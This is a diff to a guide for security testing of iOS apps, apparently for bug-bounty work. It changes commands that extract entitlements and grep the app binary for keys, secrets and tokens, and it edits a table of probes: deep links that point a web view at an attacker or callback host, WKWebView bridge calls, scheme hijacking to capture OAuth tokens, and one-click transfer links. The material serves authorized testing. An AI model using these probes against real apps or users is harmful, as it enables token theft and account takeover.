@@ -18,9 +18,11 @@ Local-storage issues on jailbroken devices are rarely in scope.
 ```bash
 unzip -q app.ipa -d ipa && APP=$(ls -d ipa/Payload/*.app)
 plutil -p "$APP/Info.plist" 2>/dev/null || python3 -c "import plistlib,sys;print(plistlib.load(open('$APP/Info.plist','rb')))"
-codesign -d --entitlements - "$APP" 2>/dev/null || ldid -e "$APP/$(basename "$APP" .app)"   # entitlements
+codesign -d --entitlements - "$APP" 2>/dev/null || ldid -e "$APP/$(basename "$APP" .app)" 2>/dev/null \
+  || strings -a "$APP/$(basename "$APP" .app)" | sed -n '/<plist/,/<\/plist>/p' | head -80   # entitlements (no codesign/ldid in the sandbox)
 strings -a "$APP/$(basename "$APP" .app)" | grep -Ei 'https?://|api[_-]?key|secret|token' | sort -u > strings.txt
-apt-get install -y radare2   # or ghidra (headless) for deeper reversing
+r2 -q -c 'aaa; afl~URL' "$APP/$(basename "$APP" .app)"   # radare2 is installed; Ghidra headless on demand
+# React Native / Cordova: the real code is JS — "$APP/main.jsbundle" or "$APP/www/"
 ```
 
 ## Static: what to read
@@ -36,7 +38,7 @@ apt-get install -y radare2   # or ghidra (headless) for deeper reversing
 
 | Class | Probe | Signal |
 |---|---|---|
-| URL scheme / universal link → web view | `app://open?url=https://attacker.tld` delivered via a web page link or `xcrun simctl openurl booted '<url>'` on a simulator build | WKWebView loads attacker page with session cookies/headers, or bridge accessible |
+| URL scheme / universal link → web view | `app://open?url=https://ios.<id>.oast.fun/` delivered via a web page link or `xcrun simctl openurl booted '<url>'` on a simulator build | WKWebView loads attacker page with session cookies/headers, or bridge accessible |
 | WKWebView bridge | from your page: `window.webkit.messageHandlers.<name>.postMessage({...})` | native action or data returned to attacker JS |
 | Scheme hijacking | another app registering the same custom scheme receives OAuth callbacks/tokens (custom schemes aren't exclusive) | token sent via custom scheme instead of universal link / ASWebAuthenticationSession |
 | Parameter injection in deep links | deep link that performs actions (`app://transfer?to=..&amount=..`, `app://settings/email?new=..`) without confirmation | one-click action on victim account |
